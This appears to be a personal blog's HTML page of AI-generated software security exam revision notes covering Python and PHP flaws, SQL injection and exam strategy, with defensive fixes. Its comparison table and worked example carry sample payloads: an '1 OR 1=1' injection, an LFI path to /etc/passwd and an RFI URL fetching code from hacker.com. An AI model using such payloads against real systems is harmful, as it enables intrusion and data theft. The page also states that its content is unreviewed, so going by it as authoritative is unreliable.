@@ -1,0 +1,624 @@
+<!DOCTYPE html><html lang="en" data-theme="dark" style="--brand-accent:#e11d2e;--brand-accent-text-dark:#ff6975;--brand-accent-text-light:#a7192a"> <head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="description" content="Syihab Dhiaulhaq's personal study library, technical writing and notes."><meta name="author" content="Syihab Dhiaulhaq"><link rel="canonical" href="https://syihabdhiaulhaq.my/study/software-security/chapters/extra-final-exam-notes/"><meta property="og:type" content="website"><meta property="og:site_name" content="hikki の blog"><meta property="og:title" content="Final exam notes · Software Security · hikki の blog"><meta property="og:description" content="Syihab Dhiaulhaq's personal study library, technical writing and notes."><meta property="og:url" content="https://syihabdhiaulhaq.my/study/software-security/chapters/extra-final-exam-notes/"><meta name="twitter:card" content="summary"><meta name="twitter:title" content="Final exam notes · Software Security · hikki の blog"><meta name="twitter:description" content="Syihab Dhiaulhaq's personal study library, technical writing and notes."><title>Final exam notes · Software Security · hikki の blog</title><script>
+      try {
+        const theme = localStorage.getItem("kyvrtseu-theme");
+        if (theme === "light" || theme === "dark")
+          document.documentElement.dataset.theme = theme;
+      } catch {}
+    </script><!-- Cloudflare Web Analytics --><script defer src="https://static.cloudflareinsights.com/beacon.min.js" data-cf-beacon="{&quot;token&quot;: &quot;04b77205afac403c9715d5351078d1d9&quot;}"></script><link rel="stylesheet" href="/_astro/_page_.CdYHZ0vZ.css">
+<link rel="stylesheet" href="/_astro/about.D4SoKciI.css">
+<style>.study-library,.study-subject{width:min(100% - 2rem,74rem);margin:1.5rem auto 4rem}.study-subject-meta,.study-badges{display:flex;flex-wrap:wrap;align-items:center;gap:.65rem}.study-subject-meta{justify-content:space-between;margin-bottom:1.25rem}.study-meta{color:var(--secondary);font-size:.85rem}.study-library .filter-bar{grid-template-columns:2fr 1fr}.study-cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,18rem),1fr));gap:1rem;padding:0;list-style:none}.study-cards article,.study-toc,.study-callout,.study-answer,.study-practice{background:var(--surface);border:1px solid var(--border);border-radius:8px;padding:1rem}.study-cards h2{font-size:1.35rem;margin:0}.study-cards p{margin:.55rem 0}.study-reading{display:grid;grid-template-columns:minmax(12rem,16rem) minmax(0,1fr);gap:clamp(1rem,3vw,2.5rem);align-items:start}.study-toc{position:sticky;top:5rem}.study-toc nav{max-height:calc(100dvh - 10rem);overflow-y:auto;font-size:.85rem}.study-toc ul{list-style:none;padding:0}.study-toc li{margin:.45rem 0}.study-toc-subheading{padding-inline-start:.8rem;color:var(--secondary)}.study-prose{min-width:0;max-width:85ch}.study-prose :is(h2,h3,h4,[id]){scroll-margin-top:5rem}.study-prose h2{font-size:1.6rem;margin:1.8rem 0 .9rem}.study-section>h2{border-inline-start:2px solid var(--crimson);padding-inline-start:.7rem}.study-prose h3{font-size:1.2rem;margin:1.5rem 0 .65rem}.study-prose h4{font-size:1rem;font-weight:650}.study-prose :is(p,ul,ol,figure,pre,table,h4,details,aside){margin-block:.75rem}.study-prose ul{list-style:disc;padding-inline-start:1.5rem}.study-prose ol{list-style:decimal;padding-inline-start:1.5rem}.study-prose a,.study-subject-meta a{color:var(--accent-text);text-decoration:underline}.study-prose table{display:block;overflow-x:auto;border-collapse:collapse}.study-prose :is(th,td){border:1px solid var(--border);padding:.45rem .65rem;text-align:start;vertical-align:top}.study-prose th{background:var(--raised)}.study-prose pre{overflow-x:auto;background:var(--raised);padding:.8rem;white-space:pre}.study-prose img{max-width:100%;height:auto}.study-callout{border-inline-start:3px solid var(--crimson)}.study-callout[data-kind=definition],.study-callout[data-kind=recall]{border-inline-start-color:var(--secondary)}.study-callout>strong{color:var(--accent-text)}.study-subject summary{cursor:pointer;font-weight:650}.study-practice-controls{display:flex;flex-wrap:wrap;align-items:center;gap:.6rem}.study-practice button,.study-practice select{color:var(--text);background:var(--raised);border:1px solid var(--border);border-radius:8px;padding:.35rem .65rem}.study-practice button:disabled{opacity:.65}@media(max-width:720px){.study-reading,.study-library .filter-bar{grid-template-columns:minmax(0,1fr)}.study-toc{position:static}.study-toc nav{max-height:40vh}}@media print{body:has(.study-subject){background:#fff;color:#000}body:has(.study-subject) :is(.hub-navbar,.hub-banner,footer,.study-toc,.study-subject-meta,.skip,.study-practice-controls){display:none!important}.study-reading{display:block}.study-subject{width:100%;margin:0}.study-prose{max-width:none}.study-prose :is(a,.study-callout>strong){color:#000}.study-prose :is(details,aside,pre,th){background:#fff;color:#000}.study-prose pre{overflow:visible;font-size:8pt}.study-prose table{display:table;width:100%}.study-prose :is(h2,h3,h4,summary){-moz-column-break-after:avoid;break-after:avoid}body.study-print-cheat .study-section:not(.study-group-cheat-sheet){display:none}}.study-subject-meta button{border:1px solid var(--border);border-radius:8px;background:var(--surface);padding:.35rem .65rem}@media print{.study-prose details::details-content{content-visibility:visible}}.study-print-heading{display:none}@media print{.study-print-heading{display:block}}
+</style>
+<link rel="stylesheet" href="/_astro/assignments.ZbixXRfw.css">
+<link rel="stylesheet" href="/_astro/_slug_.BRn8IODJ.css"><script type="module" src="/_astro/page.8D0meccd.js"></script></head> <body class="prototype-shell"> <a class="skip" href="#content">Skip to content</a> <header class="hub-navbar"> <div class="hub-navbar-inner"> <a class="hub-brand" href="/"> hikki の blog </a> <nav class="hub-desktop-nav" aria-label="Primary navigation"> <a href="/"> Home </a><a href="/study-notes/" aria-current="page"> Study Notes </a><a href="/writing/"> Writing </a><a href="/about/"> About </a> </nav> <div class="hub-nav-tools"> <details class="hub-mobile-nav"> <summary aria-label="Navigation menu"> <span>Menu</span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="m6 9 6 6 6-6"></path> </svg> </summary> <nav aria-label="Primary navigation"> <a href="/"> Home </a><a href="/study-notes/" aria-current="page"> Study Notes </a><a href="/writing/"> Writing </a><a href="/about/"> About </a> </nav> </details> <button type="button" id="open-search" aria-label="Search site" title="Search site"><svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle> </svg></button> <button type="button" id="theme" aria-label="Light mode" aria-pressed="false" title="Toggle light mode"><svg class="sun" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <circle cx="12" cy="12" r="4"></circle><path d="M12 2v2"></path><path d="M12 20v2"></path><path d="m4.93 4.93 1.41 1.41"></path><path d="m17.66 17.66 1.41 1.41"></path><path d="M2 12h2"></path><path d="M20 12h2"></path><path d="m6.34 17.66-1.41 1.41"></path><path d="m19.07 4.93-1.41 1.41"></path> </svg><svg class="moon" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="M20.985 12.486a9 9 0 1 1-9.473-9.472c.405-.022.617.46.402.803a6 6 0 0 0 8.268 8.268c.344-.215.825-.004.803.401"></path> </svg></button> </div> </div> </header> <main id="content" class="wrap hub-full-width">  <div class="study-bundle" data-study-slug="software-security" data-study-bundle="software-security"> <div class="study-workspace"> <header class="study-subject-header"> <div class="study-header-top"> <nav class="study-breadcrumb" aria-label="Breadcrumb"> <ol> <li><a href="/study-notes/">Study Notes</a></li> <li aria-hidden="true">/</li> <li> <a href="/study/software-security/">Software Security</a> </li> <li aria-hidden="true">/</li> <li aria-current="page">Chapter 10</li> </ol> </nav> <button type="button" class="study-nav-toggle" data-study-nav-open aria-controls="study-subject-nav" aria-expanded="false"> <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"> <path d="M4 6h16"></path><path d="M4 12h16"></path><path d="M4 18h16"></path> </svg>
+Contents
+</button> </div> <div class="study-header-copy"> <h1>Final exam notes</h1> <p class="study-header-description">Comprehensive revision notes organised around the final tips: languages, signature, SQLi, buffer overflow, exceptions, all labs, Assignment 2, RBAC, Chapters 6 and 8, static vs dynamic, risk and scenario questions.</p> </div> <div class="study-header-meta">  <span class="study-meta">CCSB5113</span> <span class="study-meta" aria-hidden="true">·</span>  <span class="study-meta">Eight lecture decks, seven lab handouts and three readable past papers, plus the group Assignment 2 report and classmate exam tips</span> <span class="study-meta" aria-hidden="true">·</span>  <span class="study-meta">Cybersecurity</span> <span class="study-meta" aria-hidden="true">·</span>  <span class="study-meta">
+Updated <time datetime="2026-12-11">2026-12-11</time> </span> </div> </header> <aside class="study-verification" data-status="unverified" aria-label="Verification status"> <strong>Unverified content</strong> <p>Generated from eight lectures, seven lab handouts and three readable papers (one scanned paper not transcribed). Not human-reviewed. Past-paper answers are AI reasoning, not an official key.</p> </aside> <div class="study-workspace-grid"> <aside class="study-rail study-rail-left"> <nav class="study-subject-nav" aria-label="Subject navigation"> <a class="study-nav-primary" href="/study/software-security/">
+Overview
+</a> <details class="study-nav-group" open> <summary> <span>Lectures</span> <span class="study-nav-count">8</span> </summary> <ol class="study-nav-list"> <li> <a href="/study/software-security/chapters/01-overview-and-risk-management/"> <span class="study-nav-number"> 01 </span> <span>Chapter 1: Overview and risk management</span> </a> </li><li> <a href="/study/software-security/chapters/02-secure-sdlc-and-standards/"> <span class="study-nav-number"> 02 </span> <span>Chapter 2: Secure SDLC and standards</span> </a> </li><li> <a href="/study/software-security/chapters/03-handling-input-and-sql-injection/"> <span class="study-nav-number"> 03 </span> <span>Chapter 3: Handling input and SQL injection</span> </a> </li><li> <a href="/study/software-security/chapters/04-static-analysis/"> <span class="study-nav-number"> 04 </span> <span>Chapter 4: Static analysis</span> </a> </li><li> <a href="/study/software-security/chapters/05-buffer-overflow/"> <span class="study-nav-number"> 05 </span> <span>Chapter 5: Buffer overflow</span> </a> </li><li> <a href="/study/software-security/chapters/06-broken-access-control/"> <span class="study-nav-number"> 06 </span> <span>Chapter 6: Broken access control</span> </a> </li><li> <a href="/study/software-security/chapters/07-error-and-exception-handling/"> <span class="study-nav-number"> 07 </span> <span>Chapter 7: Error and exception handling</span> </a> </li><li> <a href="/study/software-security/chapters/08-broken-authentication/"> <span class="study-nav-number"> 08 </span> <span>Chapter 8: Broken authentication</span> </a> </li> </ol> </details><details class="study-nav-group" open> <summary> <span>Labs</span> <span class="study-nav-count">1</span> </summary> <ol class="study-nav-list"> <li> <a href="/study/software-security/chapters/lab-01-lab-work-overview/"> <span class="study-nav-number"> 01 </span> <span>Lab work overview</span> </a> </li> </ol> </details><details class="study-nav-group" open> <summary> <span>Exam prep</span> <span class="study-nav-count">6</span> </summary> <ol class="study-nav-list"> <li> <a class="is-active" href="/study/software-security/chapters/extra-final-exam-notes/" aria-current="page"> <span class="study-nav-number"> 01 </span> <span>Final exam notes</span> </a> </li><li> <a href="/study/software-security/chapters/extra-supplementary-web-vulnerabilities/"> <span class="study-nav-number"> 02 </span> <span>Chapter 9: Web vulnerabilities in the past papers (supplementary)</span> </a> </li><li> <a href="/study/software-security/chapters/extra-assignment-2-secured-system/"> <span class="study-nav-number"> 03 </span> <span>Chapter 10: Assignment 2, the secured system</span> </a> </li><li> <a href="/study/software-security/chapters/extra-final-exam-focus/"> <span class="study-nav-number"> 04 </span> <span>Chapter 11: Final exam focus</span> </a> </li><li> <a href="/study/software-security/chapters/extra-mock-final-paper/"> <span class="study-nav-number"> 05 </span> <span>Chapter 12: Mock final paper</span> </a> </li><li> <a href="/study/software-security/chapters/extra-one-page-cheat-sheet/"> <span class="study-nav-number"> 06 </span> <span>Chapter 13: One-page cheat sheet</span> </a> </li> </ol> </details> <details class="study-nav-group" open> <summary> <span>Study tools</span> </summary> <ul class="study-nav-list"> <li> <a href="/study/software-security/exam-analysis/"> <span>Exam analysis</span> </a> </li><li> <a href="/study/software-security/past-papers/"> <span>Past papers</span> </a> </li><li> <a href="/study/software-security/quiz/"> <span>Practice quizzes</span> </a> </li><li> <a href="/study/software-security/flashcards/"> <span>Flashcards</span> </a> </li><li> <a href="/study/software-security/sources/"> <span>Sources</span> </a> </li> </ul> </details> </nav> <section class="study-progress" data-study-progress data-subject-id="software-security" data-quiz-total="118" data-card-total="72" data-quiz-answers="{&#34;ss-q-001&#34;:0,&#34;ss-q-002&#34;:0,&#34;ss-q-003&#34;:0,&#34;ss-q-004&#34;:0,&#34;ss-q-005&#34;:0,&#34;ss-q-006&#34;:0,&#34;ss-q-007&#34;:0,&#34;ss-q-008&#34;:0,&#34;ss-q-009&#34;:0,&#34;ss-q-010&#34;:0,&#34;ss-q-011&#34;:0,&#34;ss-q-012&#34;:0,&#34;ss-q-013&#34;:0,&#34;ss-q-014&#34;:0,&#34;ss-q-015&#34;:0,&#34;ss-q-016&#34;:0,&#34;ss-q-017&#34;:0,&#34;ss-q-018&#34;:0,&#34;ss-q-019&#34;:0,&#34;ss-q-020&#34;:0,&#34;ss-q-021&#34;:0,&#34;ss-q-022&#34;:0,&#34;ss-q-023&#34;:0,&#34;ss-q-024&#34;:0,&#34;ss-q-025&#34;:0,&#34;ss-q-026&#34;:0,&#34;ss-q-027&#34;:0,&#34;ss-q-028&#34;:0,&#34;ss-q-029&#34;:0,&#34;ss-q-030&#34;:0,&#34;ss-q-031&#34;:0,&#34;ss-q-032&#34;:0,&#34;ss-q-033&#34;:0,&#34;ss-q-034&#34;:0,&#34;ss-q-035&#34;:0,&#34;ss-q-036&#34;:0,&#34;ss-q-037&#34;:0,&#34;ss-q-038&#34;:0,&#34;ss-q-039&#34;:0,&#34;ss-q-040&#34;:0,&#34;ss-q-041&#34;:0,&#34;ss-q-042&#34;:0,&#34;ss-q-043&#34;:0,&#34;ss-q-044&#34;:0,&#34;ss-q-045&#34;:0,&#34;ss-q-046&#34;:0,&#34;ss-q-047&#34;:0,&#34;pp-sem1-2526-q01&#34;:2,&#34;pp-sem1-2526-q02&#34;:2,&#34;pp-sem1-2526-q03&#34;:3,&#34;pp-sem1-2526-q04&#34;:1,&#34;pp-sem1-2526-q05&#34;:1,&#34;pp-sem1-2526-q06&#34;:1,&#34;pp-sem1-2526-q07&#34;:1,&#34;pp-sem1-2526-q08&#34;:1,&#34;pp-sem1-2526-q09&#34;:1,&#34;pp-sem1-2526-q10&#34;:2,&#34;pp-sem1-2526-q11&#34;:1,&#34;pp-sem1-2526-q12&#34;:1,&#34;pp-sem1-2526-q13&#34;:1,&#34;pp-sem1-2526-q14&#34;:3,&#34;pp-sem1-2526-q15&#34;:1,&#34;pp-sem2-2425-q01&#34;:1,&#34;pp-sem2-2425-q02&#34;:1,&#34;pp-sem2-2425-q03&#34;:3,&#34;pp-sem2-2425-q05&#34;:3,&#34;pp-sem2-2425-q06&#34;:0,&#34;pp-sem2-2425-q07&#34;:2,&#34;pp-sem2-2425-q08&#34;:0,&#34;pp-sem2-2425-q09&#34;:1,&#34;pp-sem2-2425-q10&#34;:3,&#34;pp-sem2-2425-q11&#34;:0,&#34;pp-sem2-2425-q12&#34;:0,&#34;pp-sem2-2425-q13&#34;:1,&#34;pp-sem2-2425-q14&#34;:1,&#34;pp-sem2-2425-q15&#34;:0,&#34;pp-sem2-2526-q01&#34;:2,&#34;pp-sem2-2526-q02&#34;:3,&#34;pp-sem2-2526-q03&#34;:1,&#34;pp-sem2-2526-q04&#34;:2,&#34;pp-sem2-2526-q05&#34;:2,&#34;pp-sem2-2526-q06&#34;:2,&#34;pp-sem2-2526-q07&#34;:1,&#34;pp-sem2-2526-q08&#34;:0,&#34;pp-sem2-2526-q09&#34;:0,&#34;pp-sem2-2526-q10&#34;:0,&#34;pp-sem2-2526-q11&#34;:1,&#34;pp-sem2-2526-q12&#34;:3,&#34;pp-sem2-2526-q13&#34;:0,&#34;pp-sem2-2526-q14&#34;:2,&#34;pp-sem2-2526-q15&#34;:1,&#34;ss-q-new-001&#34;:0,&#34;ss-q-new-002&#34;:0,&#34;ss-q-new-003&#34;:0,&#34;ss-q-new-004&#34;:0,&#34;ss-q-new-005&#34;:0,&#34;ss-q-new-006&#34;:0,&#34;ss-q-new-007&#34;:0,&#34;ss-q-new-008&#34;:0,&#34;ss-q-new-009&#34;:0,&#34;ss-q-new-010&#34;:0,&#34;ss-q-ch1-001&#34;:0,&#34;ss-q-ch1-002&#34;:0,&#34;ss-q-ch1-003&#34;:3,&#34;ss-q-ch1-004&#34;:0,&#34;ss-q-ch1-005&#34;:0,&#34;ss-q-ch1-006&#34;:3,&#34;ss-q-rev-001&#34;:0,&#34;ss-q-rev-002&#34;:0,&#34;ss-q-rev-003&#34;:0,&#34;ss-q-rev-004&#34;:0,&#34;ss-q-rev-005&#34;:0,&#34;ss-q-rev-006&#34;:0,&#34;ss-q-rev-007&#34;:0,&#34;ss-q-rev-008&#34;:0,&#34;ss-q-rev-009&#34;:0,&#34;ss-q-rev-010&#34;:0,&#34;ss-q-rev-011&#34;:0}" data-card-ids="[&#34;ss-fc-001&#34;,&#34;ss-fc-002&#34;,&#34;ss-fc-003&#34;,&#34;ss-fc-004&#34;,&#34;ss-fc-005&#34;,&#34;ss-fc-006&#34;,&#34;ss-fc-007&#34;,&#34;ss-fc-008&#34;,&#34;ss-fc-009&#34;,&#34;ss-fc-010&#34;,&#34;ss-fc-011&#34;,&#34;ss-fc-012&#34;,&#34;ss-fc-013&#34;,&#34;ss-fc-014&#34;,&#34;ss-fc-015&#34;,&#34;ss-fc-016&#34;,&#34;ss-fc-017&#34;,&#34;ss-fc-018&#34;,&#34;ss-fc-019&#34;,&#34;ss-fc-020&#34;,&#34;ss-fc-021&#34;,&#34;ss-fc-022&#34;,&#34;ss-fc-023&#34;,&#34;ss-fc-024&#34;,&#34;ss-fc-025&#34;,&#34;ss-fc-026&#34;,&#34;ss-fc-027&#34;,&#34;ss-fc-028&#34;,&#34;ss-fc-029&#34;,&#34;ss-fc-030&#34;,&#34;ss-fc-031&#34;,&#34;ss-fc-032&#34;,&#34;ss-fc-033&#34;,&#34;ss-fc-034&#34;,&#34;ss-fc-035&#34;,&#34;ss-fc-036&#34;,&#34;ss-fc-037&#34;,&#34;ss-fc-038&#34;,&#34;ss-fc-039&#34;,&#34;ss-fc-040&#34;,&#34;ss-fc-041&#34;,&#34;ss-fc-042&#34;,&#34;ss-fc-043&#34;,&#34;ss-fc-044&#34;,&#34;ss-fc-045&#34;,&#34;ss-fc-046&#34;,&#34;ss-fc-047&#34;,&#34;ss-fc-048&#34;,&#34;ss-fc-049&#34;,&#34;ss-fc-050&#34;,&#34;ss-fc-051&#34;,&#34;ss-fc-052&#34;,&#34;ss-fc-053&#34;,&#34;ss-fc-054&#34;,&#34;ss-fc-055&#34;,&#34;ss-fc-056&#34;,&#34;ss-fc-057&#34;,&#34;ss-fc-058&#34;,&#34;ss-fc-059&#34;,&#34;ss-fc-060&#34;,&#34;ss-fc-061&#34;,&#34;ss-fc-062&#34;,&#34;ss-fc-063&#34;,&#34;ss-fc-064&#34;,&#34;ss-fc-065&#34;,&#34;ss-fc-066&#34;,&#34;ss-fc-067&#34;,&#34;ss-fc-068&#34;,&#34;ss-fc-069&#34;,&#34;ss-fc-070&#34;,&#34;ss-fc-071&#34;,&#34;ss-fc-072&#34;]" aria-label="Your revision progress"> <h2>Your progress</h2> <p class="study-progress-empty" data-progress-empty>
+No saved progress yet. Quiz answers and flashcard marks stay in this
+    browser.
+</p> <dl class="study-progress-stats" data-progress-stats hidden> <div data-progress-quiz-row> <dt>Quiz</dt> <dd data-progress-quiz></dd> </div> <div data-progress-cards-row> <dt>Flashcards</dt> <dd data-progress-cards></dd> </div> </dl> </section> </aside> <div class="study-workspace-main"> <div class="study-toc-inline-slot"> <details class="study-page-toc study-page-toc-inline" open data-study-toc-panel><summary>On this page</summary><nav aria-label="On this page"><ul class="study-toc-list"><li><a href="#chapter-objectives" data-toc-link="chapter-objectives">Chapter objectives</a></li><li><a href="#0-tip-map-and-priority" data-toc-link="0-tip-map-and-priority">0. Tip map and priority</a></li><li><a href="#1-two-programming-types-python-and-php" data-toc-link="1-two-programming-types-python-and-php">1. Two programming types: Python and PHP</a></li><li><a href="#2-signature" data-toc-link="2-signature">2. “Signature”</a></li><li><a href="#3-sql-injection-full-notes" data-toc-link="3-sql-injection-full-notes">3. SQL injection (full notes)</a></li><li><a href="#4-buffer-overflow-full-notes" data-toc-link="4-buffer-overflow-full-notes">4. Buffer overflow (full notes)</a></li><li><a href="#5-exceptions-return-codes-and-reading-code" data-toc-link="5-exceptions-return-codes-and-reading-code">5. Exceptions, return codes and reading code</a></li><li class="study-toc-subheading"><a href="#51-concepts" data-toc-link="51-concepts">5.1 Concepts</a></li><li class="study-toc-subheading"><a href="#52-how-to-read-if--else--catch--finally" data-toc-link="52-how-to-read-if--else--catch--finally">5.2 How to read if / else / catch / finally</a></li><li class="study-toc-subheading"><a href="#53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers" data-toc-link="53-lab-7-return-codes-in-c-exceptions-in-c-suggested-answers">5.3 Lab 7 (return codes in C, exceptions in C++), suggested answers</a></li><li><a href="#6-the-labs" data-toc-link="6-the-labs">6. The labs</a></li><li><a href="#7-assignment-2-topics-that-return-in-the-final" data-toc-link="7-assignment-2-topics-that-return-in-the-final">7. Assignment 2 topics that return in the final</a></li><li><a href="#8-rbac-and-access-control-chapter-6-condensed" data-toc-link="8-rbac-and-access-control-chapter-6-condensed">8. RBAC and access control (Chapter 6, condensed)</a></li><li><a href="#9-broken-authentication-chapter-8-condensed" data-toc-link="9-broken-authentication-chapter-8-condensed">9. Broken authentication (Chapter 8, condensed)</a></li><li><a href="#10-static-vs-dynamic-analysis-and-tools" data-toc-link="10-static-vs-dynamic-analysis-and-tools">10. Static vs dynamic analysis and tools</a></li><li><a href="#11-risk-stride-and-dread" data-toc-link="11-risk-stride-and-dread">11. Risk: STRIDE and DREAD</a></li><li><a href="#12-scenario-and-code-questions-what-to-look-for" data-toc-link="12-scenario-and-code-questions-what-to-look-for">12. Scenario and code questions: what to look for</a></li><li><a href="#13-last-hour-checklist" data-toc-link="13-last-hour-checklist">13. Last-hour checklist</a></li></ul></nav></details> </div> <div class="study-workspace-content" data-pagefind-body>  <article class="study-prose study-chapter"> <span hidden data-pagefind-meta="title">Software Security · Final exam notes</span> <section class="study-chapter-objectives" aria-labelledby="chapter-objectives"> <h2 id="chapter-objectives">Chapter objectives</h2> <ul> <li>Follow the classmates&#39; final tips topic by topic.</li><li>Revise Python and PHP vulnerable code, SQL injection, buffer overflow and exceptions.</li><li>Recall the labs, Assignment 2 controls and Chapters 6 and 8.</li><li>Compare static and dynamic analysis and score risk with STRIDE and DREAD.</li> </ul> </section> <h1 id="final-exam-notes-built-from-the-classmates-tips"><a aria-hidden="true" tabindex="-1" href="#final-exam-notes-built-from-the-classmates-tips"><span class="icon icon-link"></span></a>Final exam notes (built from the classmates’ tips)</h1>
+<aside class="study-callout" data-kind="warning"><strong>Unverified study notes</strong><p>These notes organise everything in the pack around the tips a classmate shared. The tips are second-hand and not confirmed by the lecturer. Facts marked with <code>[src: ...]</code> come from your slides, labs, assignment or past papers. Parts marked <em>Explanation (not from the slides)</em> are general knowledge added to help with Python and PHP questions; check them against your own notes. Past-paper and lab answers are AI reasoning, not an official key. Not human-reviewed.</p></aside>
+<h2 id="0-tip-map-and-priority"><a aria-hidden="true" tabindex="-1" href="#0-tip-map-and-priority"><span class="icon icon-link"></span></a>0. Tip map and priority</h2>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Tip</th><th>Where it is in these notes</th><th>Deep dive</th></tr></thead><tbody><tr><td>Python and PHP</td><td>Section 1</td><td>Ch 3, 5, 6; Lab 5</td></tr><tr><td>Signature</td><td>Section 2</td><td>Supplementary chapter (JWT); 2024/25 paper</td></tr><tr><td>SQL injection</td><td>Section 3</td><td>Ch 3; Lab 5</td></tr><tr><td>Buffer overflow</td><td>Section 4</td><td>Ch 5; Lab 6</td></tr><tr><td>Exceptions, return codes, reading <code>if/else/catch</code></td><td>Section 5</td><td>Ch 7; Lab 7</td></tr><tr><td>All the labs, some elements of Lab 2</td><td>Section 6</td><td>Lab overview</td></tr><tr><td>Assignment 2: MFA, syntactical, semantic, access control, exception handling</td><td>Section 7</td><td>Assignment 2 chapter</td></tr><tr><td>RBAC and chapters 6 and 8</td><td>Sections 8 and 9</td><td>Ch 6, Ch 8</td></tr><tr><td>Static vs dynamic, SonarQube and tools, find the vulnerability</td><td>Section 10</td><td>Ch 4</td></tr><tr><td>STRIDE or DREAD risk</td><td>Section 11</td><td>Ch 1; Lab 3</td></tr><tr><td>Scenario and code questions</td><td>Section 12</td><td>Past papers</td></tr></tbody></table>
+<p>Exam shape from three past papers: Section A has 15 multiple choice (30 marks) and Section B has 5 or 6 structured questions (70 marks). [src: softsec-sem1-2526, p. 2] [src: softsec-sem2-2425, p. 2] [src: softsec-sem2-2526, p. 2]</p>
+<p><strong>Universal answer recipe:</strong> (1) name the vulnerability, (2) say how it works in this code, (3) state the impact (confidentiality, integrity, availability), (4) give two mitigations, (5) show the fixed code when asked.</p>
+<h2 id="1-two-programming-types-python-and-php"><a aria-hidden="true" tabindex="-1" href="#1-two-programming-types-python-and-php"><span class="icon icon-link"></span></a>1. Two programming types: Python and PHP</h2>
+<p>The subject uses Python and PHP as example languages. Chapter 3 gives Python and PHP SQL injection examples, Lab 5 scans PHP and Java, and Chapter 5 contrasts Python with C. [src: chapter-3-handling-input, slides 18-24] [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 7] [src: chapter-5-buffer-overflow, slide 8]</p>
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+<table><thead><tr><th>Topic</th><th>Python</th><th>PHP</th></tr></thead><tbody><tr><td>Reads user input</td><td><code>input()</code>, <code>request.args</code></td><td><code>$_GET['id']</code>, <code>$_POST['id']</code></td></tr><tr><td>Unsafe SQL</td><td><code>"SELECT ... WHERE name = '" + user_input + "'"</code></td><td><code>"SELECT * FROM products WHERE id=$val"</code> and <code>mysqli_query($conn, $query)</code></td></tr><tr><td>Safe SQL</td><td><code>cursor.execute("SELECT * FROM users WHERE name = ?", (user_input,))</code></td><td><code>$stmt = $pdo->prepare("... WHERE id = ?"); $stmt->execute([$val]);</code></td></tr><tr><td>Buffer overflow</td><td>Safer: strings are sized automatically, resized and garbage collected</td><td>Also memory safe (<em>Explanation, not from the slides</em>)</td></tr><tr><td>File inclusion</td><td><code>open(user_path)</code> with <code>../</code> is path traversal (<em>Explanation</em>)</td><td><code>include($_GET['file'])</code>: LFI <code>../../../../etc/passwd</code>, RFI <code>?file=http://hacker.com/malicious.txt</code> [src: chapter-6-web-application-broken-access-control, slides 24-26]</td></tr><tr><td>Dangerous functions</td><td><code>eval()</code>, <code>exec()</code>, <code>os.system()</code>, <code>pickle.loads()</code> (<em>Explanation</em>)</td><td><code>eval()</code>, <code>unserialize()</code>, <code>include</code> with user input [src: softsec-sem2-2425, p. 9]</td></tr><tr><td>Exceptions</td><td><code>try / except / finally</code>, <code>with open()</code></td><td><code>try / catch / finally</code> (<em>Explanation</em>)</td></tr><tr><td>Escaping output</td><td>HTML-encode before display</td><td><code>htmlspecialchars($row['username'])</code> as in Lab 5 [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 7]</td></tr></tbody></table>
+<aside class="study-callout" data-kind="worked"><strong>Spot the flaw: PHP (Lab 5 code)</strong><pre class="astro-code github-dark-default" style="background-color:#0d1117;color:#e6edf3; overflow-x: auto;" tabindex="0" data-language="php"><code><span class="line"><span style="color:#E6EDF3">$id </span><span style="color:#FF7B72">=</span><span style="color:#E6EDF3"> $_GET[</span><span style="color:#A5D6FF">'id'</span><span style="color:#E6EDF3">] </span><span style="color:#FF7B72">??</span><span style="color:#A5D6FF"> '1 OR 1=1'</span><span style="color:#E6EDF3">;</span></span>
+<span class="line"><span style="color:#E6EDF3">$query </span><span style="color:#FF7B72">=</span><span style="color:#A5D6FF"> "</span><span style="color:#FF7B72">SELECT</span><span style="color:#FF7B72"> *</span><span style="color:#FF7B72"> FROM</span><span style="color:#A5D6FF"> users </span><span style="color:#FF7B72">WHERE</span><span style="color:#A5D6FF"> id </span><span style="color:#FF7B72">=</span><span style="color:#A5D6FF"> "</span><span style="color:#FF7B72"> .</span><span style="color:#E6EDF3"> $id;</span></span>
+<span class="line"><span style="color:#E6EDF3">$result </span><span style="color:#FF7B72">=</span><span style="color:#79C0FF"> mysqli_query</span><span style="color:#E6EDF3">($conn, $query);</span></span></code></pre><p>Tainted source: <code>$_GET['id']</code>. Unsafe concatenation of tainted data into SQL. Sink: <code>mysqli_query</code>. Attack: <code>?id=1 OR 1=1</code> returns every row. Fix: a prepared statement with a <code>?</code> placeholder (<code>$stmt = $pdo->prepare("SELECT * FROM users WHERE id = ?"); $stmt->execute([$id]);</code>) and validate that <code>id</code> is numeric. [src: lab-5-detecting-sql-injection-using-sonar-qube, p. 7]</p></aside>
